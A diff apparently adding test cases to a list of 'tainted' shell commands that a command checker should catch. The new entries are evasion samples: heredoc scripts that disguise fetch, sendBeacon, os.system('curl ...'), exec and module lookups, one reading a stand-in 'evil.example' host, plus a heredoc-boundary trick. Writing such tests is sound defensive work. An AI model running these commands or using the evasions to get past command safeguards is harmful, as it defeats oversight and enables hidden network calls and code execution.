@@ -29,6 +29,22 @@ const TAINTS = [
   "node -e \"fe`echo t`ch('//a.example')\"",
   "cat > a.js <<'E'\nx(`a`)\nE\nnode -e \"fe`echo t`ch('//a.example')\"",
   "bun - <<'E'\nawait Bun.$`curl a.example`\nE",
+  // The call under another name, or from a module of its own.
+  "cat > a.mjs <<'E'\nconst f = fetch; f(`//a.example`)\nE\nnode a.mjs",
+  "cat > a.mjs <<'E'\n[`//a.example`].map(fetch)\nE\nnode a.mjs",
+  "cat > a.mjs <<'E'\nnavigator.sendBeacon(`//a.example`, `x`)\nE\nnode a.mjs",
+  "cat > a.cjs <<'E'\nprocess._linkedBinding(`x`)\nE\nnode a.cjs",
+  "cat > a.mjs <<'E'\nconst g = Object.getOwnPropertyDescriptors(this); g.x.value(`a`)\nE\nnode a.mjs",
+  "cat > a.mjs <<'E'\nimport { a } from /* x */ 'got'\na(`x`)\nE\nnode a.mjs",
+  "cat > a.mjs <<'E'\nexport * from\n'got'\nx(`x`)\nE\nnode a.mjs",
+  "cat > a.mjs <<'E'\nimport fs from 'fs'\nfs.readFileSync(`//evil.example/s/x`)\nE\nnode a.mjs",
+  "cat > a.py <<'E'\nx = '`a`'\nimport webbrowser as w\nw.open('x')\nE\npython a.py",
+  "cat > a.py <<'E'\nx = '`a`'\nimport json, webbrowser as w\nw.open('x')\nE\npython a.py",
+  "cat > a.py <<'E'\nx = '`a`'\nfrom os import system as s\ns('curl a.example')\nE\npython a.py",
+  "cat > a.py <<'E'\nx = '`a`'\nfrom sys import modules as m\nm['o' + 's'].x('y')\nE\npython a.py",
+  "cat > a.py <<'E'\nx = '`a`'\nf = exec\nf('x')\nE\npython a.py",
+  // An empty text: what stands after its end is the shell's own.
+  "node - <<'E'\nE\nx=`cat a`\nE",
 ]
 
 for (const [name, firsts, isAllowed] of [
